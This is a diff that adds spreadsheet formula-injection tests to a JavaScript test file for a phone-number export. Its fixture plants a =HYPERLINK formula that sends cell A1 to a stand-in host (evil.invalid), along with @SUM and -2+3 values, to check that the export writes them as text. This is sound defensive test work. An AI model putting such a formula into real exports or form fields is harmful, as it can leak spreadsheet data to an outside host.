@@ -340,5 +340,23 @@ is('the exported row: type', exported.Type, 'Fax');
 is('the exported row: who it belongs to', exported['Belongs to'], 'Grace Hopper');
 is('the exported row: where it goes', exported['Routes to'], "Fax — Grace Hopper's Inbox");
 
+/* A spreadsheet runs a cell that begins with =, +, - or @. A label is typed by
+   a customer and a name by whoever added the person, and the file is made to
+   be sent on - so each such cell is written as text, the way the fax history
+   writes it. A figure that is a number stays a number. */
+const planted = Object.fromEntries(NUMBER_EXPORT_HEAD.map((head, i) => [head, numberExportRow({
+  ...voiceRows.spare,
+  did_number: '+12125550100',
+  did_name: '=HYPERLINK("https://evil.invalid/?"&A1,"Open")',
+  did_city: '@SUM(1+1)',
+  did_state: '-2+3',
+  monthly_cost: -1.5,
+})[i]]));
+const runnable = (cell) => typeof cell === 'string' && /^[=+\-@\t\r]/.test(cell);
+is('no exported cell is one a spreadsheet would run', Object.values(planted).filter(runnable), []);
+is('a planted formula in a label is written as text', Object.values(planted).includes(`'=HYPERLINK("https://evil.invalid/?"&A1,"Open")`), true);
+is('the number, which begins with +, is text too', planted[NUMBER_EXPORT_HEAD[0]], "'+12125550100");
+is('a real negative figure is left a figure', planted[NUMBER_EXPORT_HEAD[NUMBER_EXPORT_HEAD.length - 1]], -1.5);
+
 console.log(`\nnumber-row-actions: ${passed} passed, ${failed} failed`);
 process.exit(failed ? 1 : 0);
